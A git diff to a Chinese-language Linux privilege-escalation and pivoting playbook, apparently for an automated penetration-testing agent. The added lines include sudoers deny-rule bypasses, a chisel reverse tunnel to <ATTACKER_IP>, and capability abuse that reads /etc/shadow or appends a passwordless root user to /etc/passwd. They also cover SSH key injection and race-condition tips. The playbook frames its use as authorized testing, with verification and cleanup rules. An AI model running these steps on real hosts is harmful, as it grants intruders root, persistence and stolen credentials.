@@ -1,6 +1,5 @@
 # Linux 本地提权参考手册 (Linux Privilege Escalation Playbooks)
-
-> 整理自业界权威 Linux 提权检查清单 (GTFOBins / LinPEAS 规范)，采用 ExpeL 规则状态机持续维护。
+> 维护说明：本手册为 Aegis 通用战术参考，命令以本机 Kali 工具链实测为准；修改请同步 SKILL.md 索引与 docs/designs/60-常规渗透测试技能缺漏审计与参考库补全方案.md。
 
 ---
 
@@ -53,10 +52,20 @@ ls -ld <TARGET_DIR> <TARGET_PATH> 2>/dev/null
 ```
 - **root 直接可写/待建目标路径**：若目标文件可写、或目标文件尚不存在但父目录对当前用户可写，直接写入可执行提权脚本（`#!/bin/sh` + 赋予权限/读目标/弹 shell，`chmod +x`），再以 `sudo <TARGET_PATH>` 触发执行。
 - **非 root 中转用户文件权限滥用**：当 `sudo -l` 显示 `(other_user) NOPASSWD: /bin/cp` 等文件复制/写入命令且本地开放 SSH 时，在 `/tmp` 生成临时密钥对，用该 `sudo -u <other_user>` 权限将公钥写入对方 `~/.ssh/authorized_keys`（并保持 `600` 权限），随后以 `other_user` 登录并**立即重跑 `sudo -l -n` 与 SUID 排查**。
+- **sudoers DENY 精确匹配绕过**：`!command arg1 arg2` 是对完整命令行做**精确字符串匹配**，追加一个额外参数（甚至空参数 `""`）即变成另一条命令，可绕过 DENY 但仍命中更宽的 allow 规则；
+- **wrapper 子串黑名单漏同义 flag**：sudo 授权指向 wrapper 且用子串/黑名单过滤危险参数时，改用未拉黑的同义写法（如 `find -execdir`、`tar --to-command`、`git -c alias.x=...`），先枚举该二进制完整 flag 命名空间再挑；
 - **标准二进制作业**：其余系统二进制对照 GTFOBins 查看对应 `sudo` 利用参数。
 
 ### 3. 验证判据 (Oracle)
 - 成功利用 sudo 执行特权操作，回显 `root` 权限内容。
+
+### 4. 注意事项与限制
+- `sudo -l -n` 只反映当前会话的非交互免密授权矩阵：无回显或仅列出部分命令时，不代表该用户完全没有 sudo 面，须结合 `ls -ld <TARGET_DIR> <TARGET_PATH>` 的属主/权限复核，不能只看命令名就下结论；
+- `sudo -l` 自身被口令挡住或无回显时，可直读 `/etc/sudoers`、`/etc/sudoers.d/*`、`/etc/doas.conf`（**若可读**）；使用 doas 的发行版属同一攻击面，按 `doas.conf` 语法复核授权矩阵；
+- 写入/待建目标脚本必须以 `#!/bin/sh` 开头并用 `chmod +x` 赋予可执行位，触发方式固定为 `sudo <TARGET_PATH>`；提权写入只落在 `sudo -l` 授权目标上，不得改写成系统已有二进制或其他系统文件；
+- 走非 root 中转用户时，`authorized_keys` 只追加公钥、权限保持 `600`，不得覆盖对方已有条目；以 `other_user` 登录后必须**立即重跑 `sudo -l -n` 与 SUID 排查**，不能停在中转账户；
+- 标准二进制只能按 GTFOBins 对应 `sudo` 用法执行，不得盲试参数；是否成功一律以 §3 的 root 回显为准，命令无报错不等于提权成功；
+- 目标文件/父目录不可写且无 GTFOBins 匹配时，如实记录「sudo 规则存在但当前路径不可利用」，不得强改系统文件；新增脚本、`authorized_keys` 条目与临时密钥对需登记并在收尾时清理。
 
 ---
 
@@ -80,19 +89,23 @@ find /etc/cron* -writable 2>/dev/null
 ```
 
 ### 3. 验证判据 (Oracle)
-- 发现属主为 root 但包含可写脚本的定时任务，或发现仅监听本地的未鉴权管理服务。
+- 发现属主为 root 但包含可写脚本的定时任务只是**候选**：须实证该任务确以 root 执行并取得 `euid=0(root)`（或属主 `4755 root` 的落地文件，如 `/tmp/rootbash`），且 syslog 显示该 tick 执行成功，才算提权成立；
+- 发现仅监听本地的未鉴权管理服务，也须实际取到服务数据/管理回显，仅“有监听”不算结论。
 
-### 4. 负向约束与防假突破纪律
+### 4. 注意事项与限制
 - **严格排查 PATH 劫持真实性**：即使低权用户（如 `staff` 组）对 `/usr/local/bin` 等前序 PATH 目录具备写权限，也必须先实证证明“是否存在 root 计划任务正在调用未加绝对路径限定的同名外部命令”。严禁仅凭“目录可写且 PATH 排前”就凭空臆想计划任务必然会触发劫持；
 - **禁止等待超长时延周期**：若某个定时任务的触发周期为天级（如 `cron.daily` 设在次日 06:25）或周级，且系统不存在 `anacron` 或任何受控手动触发路径，严禁将提权判定押宝于长时间死等轮询，必须判定该方向在当前评估周期内不具备可行性，立即收敛并回退至本地 SUID 二进制或应用漏洞攻坚；
 - **防范 Dash 权限自降陷阱**：Debian/Ubuntu 等发行版中 `/bin/sh` 默认软链至 `dash`。当以普通用户启动属主为 root 的 SUID dash 副本时，若未指定保留特权参数（老版本 dash 不支持 `-p`），shell 将在初始化瞬间主动将 `euid` 降回实际 `uid`，导致简单的 `cp /bin/sh /tmp/rootsh; chmod 4755` 提权 PoC 失效。
+- **符号链接翻转须保证原子语义**：`ln -sf` 不带 `-T` 在目标已存在/为目录时不会严格覆盖，竞态窗口会塌陷；翻转必须用 `ln -sfT` 或 `unlink && ln -s`；
+- **警惕 wrapper copy-then-check 竞态转移**：若包装脚本为 `cp <script> /tmp/.cache.$$ ; md5sum ; bash` 模式，竞态点转移到 copy 步骤，需在 copy 与校验之间替换符号链接；
+- **sha256 并非更安全**：`sha256sum -c` 的 CPU 开销比 md5 更大，校验与执行两次 open 之间的窗口反而**更宽**，不要因“sha256 更强”放弃该方向。
 
 ---
 
 ## 本地端口转发与两层跳板隧道 (Tunneling & Pivoting) <a id="tunneling-pivoting"></a>
 `[ExpeL Confidence: 3 | Hits: 1]`
 
-### 1. 适用场景与时序
+### 1. 适用场景
 - **回环服务三级取用优先级**（按成本从低到高）：① **靶机已有 Shell 直接内连**（如 `nc 127.0.0.1 <PORT>`、`ssh -p <PORT> user@127.0.0.1`）> ② **靶机侧中继转发**（`setsid socat ... </dev/null >/tmp/fw.log 2>&1 &`）> ③ **`ssh -L/-R` 隧道**；
 - **两层攻防拓扑时序**：先突破第一层靶机获得普通 Shell ➔ 本地枚举（`ss -tlpn`）发现私有服务仅监听在内部 `127.0.0.1:INTERNAL_PORT` ➔ 选用上述最低成本通路访问 ➔ 针对目标端口启动第二层漏洞分析；
 
@@ -111,7 +124,7 @@ nc -zv 127.0.0.1 LOCAL_PORT
 
 # 4. chisel：反向 SOCKS5（目标可出网、只需上传单个静态二进制）
 # 攻击机：起服务端并允许反向隧道
-chisel server -p 8080 --reverse -v
+chisel server -p 8080 --reverse --socks5 -v
 # 靶机侧（上传对应架构的 chisel 后执行）：
 ./chisel client <ATTACKER_IP>:8080 R:socks
 # 攻击机本地 1080 即为 SOCKS5（proxychains4 默认指向 127.0.0.1:1080）
@@ -142,6 +155,25 @@ ssh -R 9000:127.0.0.1:INTERNAL_PORT -N -f user@TARGET_IP
 # 9. 每增加一层跳板，重新验证：代理链是否存活、DNS 是否泄漏、原始入口是否仍可用
 ```
 
+### 3. 验证判据 (Oracle)
+- **最低成本通路**：`nc -zv 127.0.0.1 LOCAL_PORT` 回显 `succeeded`/`open`（第 3 步），且 `nc 127.0.0.1 <PORT>` 取到的 banner 与 `ss -tlpn` 中该内部端口的服务标识一致；
+- **socat 中继**：从攻击机 `nc <TARGET_IP> EXPOSED_PORT` 回显与靶机内连 `127.0.0.1:TARGET_PORT` 完全一致（同 banner/同协议应答），才算通路成立；
+- **chisel / ssh -D SOCKS**：`proxychains4 -q curl -s -m 8 http://127.0.0.1:INTERNAL_PORT/` 返回内部服务的真实响应体（而非连接超时/拒绝），`proxychains4 -q nmap -sT -Pn -n -p INTERNAL_PORT <INTERNAL_CIDR> --open` 命中目标端口；
+- **ligolo-ng**：proxy 交互中 `session` 列到 agent、`start` 后 `ip route` 含新加的回程路由，且能直接 `curl`/`nmap` 内网而不依赖 proxychains；
+- **单端口反向转发（第 5/8 步）**：攻击机 `127.0.0.1:9000` 上的服务指纹与远端 `INTERNAL_PORT` 一致；
+- **多级跳板（第 9 步）**：每层都需复验代理链存活、DNS 不泄漏、原始入口仍可用；隧道通但服务无应答时，只能判定“通路建立”，不得据此断定目标服务不存在或已下线。
+
+### 4. 注意事项与限制
+- 严守三级取用优先级（靶机内连 > 靶机侧 socat 中继 > `ssh -L/-R` 隧道），能用最低成本通路就不要引入额外代理层；
+- 分清方向再动手：`-L` 在攻击机侧监听（推荐、无靶机残留），`-R` 用于目标出网受限的反向回连；方向搞反的典型症状是“端口开着但无任何应答”；
+- `R:socks` 依赖服务端 `--socks5`：去掉该 flag 后客户端仍能连上但拿不到 SOCKS 代理（`proxychains` 全超时），不得误改回 `-v`；
+- `ssh -L` 支持三段式 `LOCAL:host:port`（经跳板访问第三方主机），仅写 `LOCAL:PORT` 时默认连靶机自身 `127.0.0.1`；
+- 靶机侧 `socat`/`chisel`/`ligolo-agent` 必须后台化（`setsid ... </dev/null >/tmp/fw.log 2>&1 &`）并记录 PID，收尾统一清理；上传的静态二进制、`ip tuntap`/`ip route` 变更同样需要登记与回滚；
+- `proxychains` 下 `nmap` 必须用 `-sT`，`-sS` 原始包无法走代理（第 7 步注释），否则得到全量虚假 filtered；
+- `ligolo-ng` 依赖 tun 设备与攻击机 root，无此条件时退回 chisel 或 `ssh -D`；
+- SOCKS 只代理 TCP，UDP/ICMP 探测拿不到结果，不能据此否定内部主机存在；
+- 端口映射仅是通路而非漏洞；只对已确认的目标端口做验证（`-p` 精确端口），不得借隧道对内部网段做超范围全端口扫描。
+
 ---
 
 ## 受限 Shell 逃逸与凭据猎杀 (Restricted Shell & Credential Hunt) <a id="rbash-credentials"></a>
@@ -157,6 +189,7 @@ ssh -R 9000:127.0.0.1:INTERNAL_PORT -N -f user@TARGET_IP
 sshpass -p '<PASS>' ssh -o StrictHostKeyChecking=no -p <PORT> <USER>@<TARGET_IP> -t "/bin/bash"
 sshpass -p '<PASS>' ssh -o StrictHostKeyChecking=no -p <PORT> <USER>@<TARGET_IP> "id; sudo -l -n"
 sshpass -p '<PASS>' scp -o StrictHostKeyChecking=no -P <PORT> <USER>@<TARGET_IP>:/path/to/file .
+# scp/SFTP 由 sshd 侧处理，不受 rbash 的 cat/PATH 限制，可直接取回被禁读文件（前提：sshd 开启 sftp/scp）
 # 若已写入己方临时公钥至 ~/.ssh/authorized_keys，后续直接 ssh -i <KEY_PATH> 复用会话
 
 # 2. 定向扫描敏感凭据与配置文件
@@ -176,6 +209,22 @@ awk -F: '$3==0 || $3>=1000 {printf "[%s] uid=%s gid=%s home=%s\n",$1,$3,$4,$6}' 
 env
 getcap -r / 2>/dev/null
 ```
+
+### 3. 验证判据 (Oracle)
+- **rbash 逃逸**：`ssh -t "/bin/bash"` 或单次远端命令（第 1 步）返回正常回显，而非 `rbash: xxx: restricted`；进入后 `echo $0` / `cd /` / 设置 `PATH` 均不再被拒绝，即证明已落到非受限 bash（由 sshd 直接拉起，不经过登录 shell 的 rbash 初始化）；
+- **凭据有效性**：`sshpass -p '<PASS>' ssh ... "id"` 回显目标用户 `uid/gid`，才算口令确实可用；`ssh-keygen -y -f <KEY>` 能导出公钥（且写入 `authorized_keys` 后 `ssh -i <KEY>` 免密登录成功），才算私钥可用；`ssh-keygen -lf` 对 `.pub`/`authorized_keys` 输出的指纹即该主机受信密钥清单；
+- **私钥副本已比对**：同一用户的多份私钥（`id_rsa` 与 `.backup/.ssh/id_rsa`）已 `diff`，差异结论明确（不同即存在两把可用钥匙）；
+- **账号表审计收敛**：`awk` 输出中 uid=0 的非 root 行、或 `grep -nE '^[^:]*[[:space:]]+:'` 命中的空白字符用户名，必须再用 `/etc/shadow` 可读性或实际登录验证，才能判定为可用后门账号；
+- **能力位**：`getcap -r /` 命中的二进制需能实际越过原权限（读到原本 `Permission denied` 的文件或切换 `uid`），仅“有 cap 标记”不算结论。
+
+### 4. 注意事项与限制
+- rbash 限制的是登录 shell 的内建与 `PATH`，不必然阻断 sshd 执行命令：`-t "/bin/bash"` 与单次远端命令是首选，但若服务端配置了 `ForceCommand`/`PermitTTY no`，该通路可能仍被拦，应如实记录为“逃逸受阻待复测”而非断言无解；
+- 端口转发不绕过 MAC：SELinux/AppArmor 在内核层对所有 ssh 派生进程生效，除 `ForceCommand`/`PermitTTY no` 外还须看 `getenforce`/`aa-status`，转发通但取不到文件时按 MAC 排查而非断言无解；
+- `sshpass` 会把口令暴露在进程表与命令行中，仅限授权靶场使用；一旦公钥写入成功，后续一律改用 `ssh -i <KEY_PATH>` 复用会话，避免重复暴露口令；
+- 凭据猎杀全程只读：除按授权写入 `~/.ssh/authorized_keys` 外，不得修改目标 `.bash_history`、`.env`、`config*.php` 等文件；新增的 `authorized_keys` 条目、临时密钥对必须登记并在收尾时清理；
+- `find /` 在受限环境下会因权限大量静默失败（`2>/dev/null`），输出为空 **不等于** 无凭据，需换到家目录、`/var/www`、`/opt` 等可读范围复核；
+- 同名诱饵账号与空白字符用户名是常见陷阱，profile 行本身不足以定性，须以认证结果为准；
+- `scp` 取回的私钥/配置属于敏感样本，必须落在本次运行 `work/` 目录，禁止散落到宿主机 `/tmp`。
 
 ---
 
@@ -206,6 +255,9 @@ getcap -r / 2>/dev/null | grep -E 'cap_dac_read_search|cap_dac_override'
 # 命中后例如：<BIN> -c 'cat /etc/shadow' 或 tar 打包后取回
 # cap_setuid / cap_setgid：直接切 UID
 # 命中后例如：<BIN> -c 'import os; os.setuid(0); os.system("id")'
+# cap_dac_override：绕过写权限检查（追加 root 用户；注意 shadow 同步风险）
+# 命中后例如：<BIN> -c 'open("/etc/passwd","a").write("pwned::0:0::/root:/bin/bash\n")'
+# 追加 passwd 后常需同步 /etc/shadow 条目（或改用 chpasswd），否则登录校验失败；操作前先备份两份文件
 # cap_sys_admin：挂载/命名空间能力，结合容器逃逸使用
 
 # 4) Docker socket（容器内或宿主低权均可遇到）
@@ -232,6 +284,9 @@ lxc image list 2>/dev/null | head
 
 ### 4. 注意事项与限制
 - 先只读（列目录/读文件），再谈写入；写入的 SUID 二进制必须记录路径并清理；
+- 改 `/etc/passwd` 追加 root 用户后常需同步 `/etc/shadow` 条目（或直接 `chpasswd`），只改 passwd 往往登录校验失败甚至锁死账号；操作前先备份两份文件；
+- user-namespace / OverlayFS copy-up 后 `cap_setuid` 未必保留（如 GameOver(lay) 修复后），失败时应快速改用 `cap_dac_read_search` 读目标文件，不要死磕 setuid；
+- `cap_net_raw` 需有实际流量才可嗅探，无业务流量时不得据此判「无凭据」；
 - cgroup v2 + 内核 ≥5.8 时 `release_agent` 逃逸通常失效，不要死磕；
 - 容器内 `root`（uid=0）不等于宿主 root，结论必须写明「容器内/宿主」；
 - 逃逸动作风险极高，仅在授权且明确允许时执行。
